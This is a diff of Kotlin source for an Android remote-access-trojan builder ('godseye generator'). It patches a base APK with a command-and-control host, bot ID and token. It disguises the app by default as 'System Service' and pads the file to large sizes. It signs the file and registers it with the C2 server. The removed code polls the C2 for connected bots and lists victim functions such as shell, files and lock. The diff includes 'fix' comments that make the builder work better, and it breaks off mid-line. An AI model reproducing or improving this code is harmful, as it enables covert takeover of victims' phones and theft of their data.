@@ -1,13 +1,11 @@
 package com.godseye.generator
 
 import android.app.Activity
-import android.app.AlertDialog
 import android.content.Intent
 import android.graphics.Bitmap
 import android.graphics.BitmapFactory
 import android.graphics.Color
 import android.graphics.Typeface
-import android.graphics.drawable.BitmapDrawable
 import android.graphics.drawable.GradientDrawable
 import android.net.Uri
 import android.os.Build
@@ -82,22 +80,19 @@ class BuilderActivity : Activity() {
 
     private val PREFS  by lazy { getSharedPreferences("ge_gen", MODE_PRIVATE) }
     private val PREF_BOT   = "pending_bot_id"
-    private val PREF_STATE = "pending_state"   // "waiting" | "connected"
+    private val PREF_STATE = "pending_state"
 
     private val PICK_ICON = 41
 
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
-        // resume pending session if user left to install the APK
         val pendingBot = PREFS.getString(PREF_BOT, null)
         val pendingState = PREFS.getString(PREF_STATE, null)
         if (pendingBot != null && pendingState == "connected") {
-            showBotConnected(pendingBot, null)
-            return
+            showBotConnected(pendingBot, null); return
         }
         if (pendingBot != null) {
-            showWaitingForBot(pendingBot)
-            return
+            showWaitingForBot(pendingBot); return
         }
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.R && !Environment.isExternalStorageManager()) {
             showPermissionScreen(); return
@@ -105,10 +100,7 @@ class BuilderActivity : Activity() {
         showActivationScreen()
     }
 
-    override fun onDestroy() {
-        stopPolling()
-        super.onDestroy()
-    }
+    override fun onDestroy() { stopPolling(); super.onDestroy() }
 
     private fun dp(v: Int) = (v * resources.displayMetrics.density).toInt()
 
@@ -132,8 +124,6 @@ class BuilderActivity : Activity() {
         text = t; typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
         textSize = 11f; setPadding(0, dp(10), 0, dp(4))
     }
-
-    // ── storage permission ────────────────────────────────────────────
 
     private fun showPermissionScreen() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
@@ -161,8 +151,6 @@ class BuilderActivity : Activity() {
             finish()
         }
     }
-
-    // ── activation ────────────────────────────────────────────────────
 
     private fun showActivationScreen() {
         val prefs = getSharedPreferences("ge_session", MODE_PRIVATE)
@@ -238,8 +226,6 @@ class BuilderActivity : Activity() {
         }
     }
 
-    // ── admin panel ───────────────────────────────────────────────────
-
     private fun showAdminPanel() {
         val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
         val card = LinearLayout(this).apply {
@@ -303,10 +289,7 @@ class BuilderActivity : Activity() {
         btnBuilder.setOnClickListener { showBuilderScreen() }
     }
 
-    // ── builder ───────────────────────────────────────────────────────
-
     private fun showBuilderScreen() {
-        // clear any pending session when user explicitly returns to builder
         PREFS.edit().remove(PREF_BOT).remove(PREF_STATE).apply()
         BuildMonitorService.stop(this)
 
@@ -419,8 +402,6 @@ class BuilderActivity : Activity() {
         btnGenerate.setOnClickListener { onGenerate() }
     }
 
-    // ── icon import (file picker only — no device cloning) ────────────
-
     private fun pickIcon() {
         val intent = Intent(Intent.ACTION_GET_CONTENT).apply {
             type = "image/*"
@@ -447,8 +428,6 @@ class BuilderActivity : Activity() {
         }
     }
 
-    // ── generate ──────────────────────────────────────────────────────
-
     private fun onGenerate() {
         val label   = etAppName.text.toString().trim().ifBlank { "System Service" }
         val pkg     = etPkg.text.toString().trim().ifBlank { "com.android.systemservice" }
@@ -468,8 +447,8 @@ class BuilderActivity : Activity() {
                     c2Host      = C2_HOST,
                     c2Port      = C2_PORT,
                     botId       = botId,
-                    genId       = "gen_${System.currentTimeMillis()}",
-                    tokenHash   = java.util.UUID.randomUUID().toString().replace("-", ""),
+                    genId       = Identity.genId(this@BuilderActivity),
+                    tokenHash   = Identity.sha256(Identity.genToken(this@BuilderActivity)),
                     appLabel    = label,
                     pkgName     = pkg,
                     scheme      = "ws",
@@ -482,27 +461,33 @@ class BuilderActivity : Activity() {
                 )
 
                 val patched = ApkPatcher.patch(baseApk, spec, cacheDir)
-                tvStatus.post { tvStatus.text = "[*] signing..." }
+                tvStatus.post { tvStatus.text = "[*] patching done, writing unsigned..." }
 
+                // P3 fix: pad BEFORE signing so v2 signature covers the pad entry
                 val unsignedFile = File(cacheDir, "unsigned.apk").apply { writeBytes(patched) }
-                val signedFile   = File(cacheDir, "signed.apk").apply { delete() }
-                val okSign = Signer.sign(this, unsignedFile, signedFile)
+                val toSign = if (sizeMb > 0) {
+                    tvStatus.post { tvStatus.text = "[*] padding to ${sizeMb} MB..." }
+                    padStreaming(unsignedFile, sizeMb)
+                } else unsignedFile
+
+                tvStatus.post { tvStatus.text = "[*] signing..." }
+                val signedFile = File(cacheDir, "signed.apk").apply { delete() }
+                val okSign = Signer.sign(this, toSign, signedFile)
                 if (!okSign || !signedFile.exists()) {
                     tvStatus.post { tvStatus.text = "[!] signing failed"; btnGenerate.isEnabled = true }
                     return@Thread
                 }
 
-                val finalFile = if (sizeMb > 0) {
-                    tvStatus.post { tvStatus.text = "[*] padding to ${sizeMb} MB..." }
-                    padStreaming(signedFile, sizeMb)
-                } else signedFile
-
                 val outName = "${label.replace(Regex("[^A-Za-z0-9 ]"), "").replace(" ", "_")}_v$version.apk"
                 val outFile = File(Environment.getExternalStoragePublicDirectory(
                     Environment.DIRECTORY_DOWNLOADS), outName)
-                FileOutputStream(outFile).use { it.write(finalFile.readBytes()) }
+                // P12 fix: create Downloads dir if missing
+                outFile.parentFile?.mkdirs()
+                FileOutputStream(outFile).use { it.write(signedFile.readBytes()) }
 
-                // persist session + start foreground monitor with notification
+                // P6 fix: register generator with C2 before monitoring
+                C2Register.register(C2_HOST, C2_PORT, spec.genId, spec.tokenHash)
+
                 PREFS.edit().putString(PREF_BOT, botId).putString(PREF_STATE, "waiting").apply()
                 BuildMonitorService.start(this, botId)
 
@@ -516,8 +501,6 @@ class BuilderActivity : Activity() {
             }
         }.start()
     }
-
-    // ── icon set builder ──────────────────────────────────────────────
 
     private fun buildIconSet(): Map<String, ByteArray> {
         val src = iconBytes ?: return emptyMap()
@@ -537,19 +520,15 @@ class BuilderActivity : Activity() {
         )
     }
 
-    // ── streaming pad (no OOM at 300 MB – 1 GB) ───────────────────────
-
-    private fun padStreaming(signedFile: File, sizeMb: Int): File {
+    private fun padStreaming(srcFile: File, sizeMb: Int): File {
         val target  = sizeMb.toLong() * 1024L * 1024L
-        val srcLen  = signedFile.length()
-        if (srcLen >= target) return signedFile
+        val srcLen  = srcFile.length()
+        if (srcLen >= target) return srcFile
         val padSize = target - srcLen
 
-        val tmp = File(cacheDir, "padded.apk").apply { delete() }
+        val tmpPad = File(cacheDir, "pad.bin").apply { delete() }
         val crc = java.util.zip.CRC32()
-
-        // stream 1 MB chunks, update CRC on the fly, never hold full pad in RAM
-        FileOutputStream(tmp).use { fos ->
+        java.io.FileOutputStream(tmpPad).use { fos ->
             var remaining = padSize
             val chunk = ByteArray(1024 * 1024)
             val rnd = java.util.Random()
@@ -562,10 +541,9 @@ class BuilderActivity : Activity() {
             }
         }
 
-        // append pad as a STORED zip entry — rewrite zip with pad entry included
-        val out = File(cacheDir, "final.apk").apply { delete() }
-        java.util.zip.ZipInputStream(signedFile.inputStream()).use { zin ->
-            java.util.zip.ZipOutputStream(FileOutputStream(out)).use { zout ->
+        val out = File(cacheDir, "padded.apk").apply { delete() }
+        java.util.zip.ZipInputStream(srcFile.inputStream()).use { zin ->
+            java.util.zip.ZipOutputStream(java.io.FileOutputStream(out)).use { zout ->
                 var e = zin.nextEntry
                 while (e != null) {
                     val data = zin.readBytes()
@@ -585,8 +563,7 @@ class BuilderActivity : Activity() {
                 dummy.compressedSize = padSize
                 dummy.crc = crc.value
                 zout.putNextEntry(dummy)
-                // stream the pad file into the zip entry
-                java.io.FileInputStream(tmp).use { fis ->
+                java.io.FileInputStream(tmpPad).use { fis ->
                     val buf = ByteArray(1024 * 1024)
                     while (true) {
                         val r = fis.read(buf)
@@ -597,11 +574,9 @@ class BuilderActivity : Activity() {
                 zout.closeEntry()
             }
         }
-        tmp.delete()
+        tmpPad.delete()
         return out
     }
-
-    // ── post-build: waiting for bot (persistent + notification) ───────
 
     private fun showWaitingForBot(botId: String) {
         PREFS.edit().putString(PREF_BOT, botId).putString(PREF_STATE, "waiting").apply()
@@ -612,150 +587,4 @@ class BuilderActivity : Activity() {
             setPadding(dp(30), dp(40), dp(30), dp(40)); gravity = Gravity.CENTER_HORIZONTAL
             layoutParams = RelativeLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
-            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp(30),0,dp(30),0) }
-        }
-        val tvTitle = TextView(this).apply {
-            text = "WAITING FOR BOT..."; typeface = Typeface.DEFAULT_BOLD
-            setTextColor(Color.parseColor("#00ff41")); textSize = 20f; letterSpacing = 0.1f
-            setPadding(0,0,0,dp(8))
-        }
-        val tvBot = TextView(this).apply {
-            text = "bot id: $botId"; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#2a5a2a")); textSize = 12f; setPadding(0,0,0,dp(24))
-        }
-        val tvState = TextView(this).apply {
-            text = "◦ polling C2 for connection..."; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#7aff9a")); textSize = 13f; setPadding(0,0,0,dp(24))
-        }
-        val btnSkip = Button(this).apply {
-            text = "BACK TO BUILDER"; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#2a5a2a")); background = bgStroke("#1c3a1c")
-            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(40))
-        }
-        card.addView(tvTitle); card.addView(tvBot); card.addView(tvState); card.addView(btnSkip)
-        root.addView(card); setContentView(root)
-
-        btnSkip.setOnClickListener {
-            stopPolling()
-            PREFS.edit().remove(PREF_BOT).remove(PREF_STATE).apply()
-            BuildMonitorService.stop(this)
-            showBuilderScreen()
-        }
-
-        val poll = object : Runnable {
-            override fun run() {
-                Thread {
-                    try {
-                        val conn = URL("http://$C2_HOST:$C2_PORT/api/gen/bots?master_key=$MASTER_KEY")
-                            .openConnection() as HttpURLConnection
-                        conn.connectTimeout = 5_000; conn.readTimeout = 5_000
-                        val j = JSONObject(conn.inputStream.bufferedReader().readText())
-                        val bots = j.optJSONArray("bots")
-                        var found: JSONObject? = null
-                        if (bots != null) {
-                            for (i in 0 until bots.length()) {
-                                val b = bots.getJSONObject(i)
-                                if (b.optString("bot") == botId) { found = b; break }
-                            }
-                        }
-                        val bot = found
-                        runOnUiThread {
-                            if (bot != null && bot.optBoolean("online")) {
-                                stopPolling()
-                                PREFS.edit().putString(PREF_STATE, "connected").apply()
-                                BuildMonitorService.updateConnected(this@BuilderActivity, botId)
-                                showBotConnected(botId, bot.optJSONObject("perms"))
-                            } else {
-                                tvState.text = "◦ waiting for bot to connect..."
-                                statusHandler.postDelayed(this, 5_000)
-                            }
-                        }
-                    } catch (_: Throwable) {
-                        runOnUiThread {
-                            tvState.text = "◦ C2 unreachable, retrying..."
-                            statusHandler.postDelayed(this, 8_000)
-                        }
-                    }
-                }.start()
-            }
-        }
-        pollRunnable = poll
-        statusHandler.post(poll)
-    }
-
-    private fun stopPolling() {
-        pollRunnable?.let { statusHandler.removeCallbacks(it) }
-        pollRunnable = null
-    }
-
-    // ── bot connected: permission status ──────────────────────────────
-
-    private fun showBotConnected(botId: String, perms: JSONObject?) {
-        PREFS.edit().putString(PREF_BOT, botId).putString(PREF_STATE, "connected").apply()
-
-        val root = RelativeLayout(this).apply { setBackgroundColor(Color.parseColor("#050805")) }
-        val scroll = ScrollView(this)
-        val card = LinearLayout(this).apply {
-            orientation = LinearLayout.VERTICAL; background = bgStroke("#1c3a1c")
-            setPadding(dp(25), dp(30), dp(25), dp(30))
-            layoutParams = RelativeLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT
-            ).also { it.setMargins(dp(20), dp(20), dp(20), dp(20)) }
-        }
-
-        card.addView(TextView(this).apply {
-            text = "BOT CONNECTED"; typeface = Typeface.DEFAULT_BOLD
-            setTextColor(Color.parseColor("#00ff41")); textSize = 20f; letterSpacing = 0.1f
-            setPadding(0,0,0,dp(4))
-        })
-        card.addView(TextView(this).apply {
-            text = "bot: $botId"; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#2a5a2a")); textSize = 11f; setPadding(0,0,0,dp(20))
-        })
-
-        val detail = perms
-        var granted = 0; var total = 0
-        val fnList = mutableListOf("shell", "files", "lock")
-        if (detail != null) {
-            detail.keys().forEach { k ->
-                total++
-                if (detail.optBoolean(k)) { granted++; fnList.add(k) }
-            }
-        }
-        card.addView(TextView(this).apply {
-            text = "PERMISSIONS: $granted/$total granted"
-            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#7aff9a"))
-            textSize = 13f; setPadding(0,0,0,dp(8))
-        })
-        card.addView(TextView(this).apply {
-            text = "AVAILABLE FUNCTIONS:\n" + fnList.joinToString("\n") { "  • $it" }
-            typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#00ff41"))
-            textSize = 12f; setPadding(0, dp(8), 0, dp(20))
-        })
-        if (detail != null) {
-            card.addView(TextView(this).apply {
-                val sb = StringBuilder("DETAIL:\n")
-                detail.keys().forEach { k ->
-                    sb.append("  ${if (detail.optBoolean(k)) "✓" else "✗"} $k\n")
-                }
-                text = sb.toString().trimEnd()
-                typeface = Typeface.MONOSPACE; setTextColor(Color.parseColor("#2a5a2a"))
-                textSize = 11f; setPadding(0,0,0,dp(20))
-            })
-        }
-
-        val btnBack = Button(this).apply {
-            text = "BACK TO BUILDER"; typeface = Typeface.MONOSPACE
-            setTextColor(Color.parseColor("#2a5a2a")); background = bgStroke("#1c3a1c")
-            layoutParams = LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(40))
-        }
-        btnBack.setOnClickListener {
-            PREFS.edit().remove(PREF_BOT).remove(PREF_STATE).apply()
-            BuildMonitorService.stop(this)
-            showBuilderScreen()
-        }
-        card.addView(btnBack)
-
-        scroll.addView(card); root.addView(scroll); setContentView(root)
-    }
-}
+            ).also { it.addRule(RelativeLayout.CENTER_IN_PARENT); it.setMargins(dp
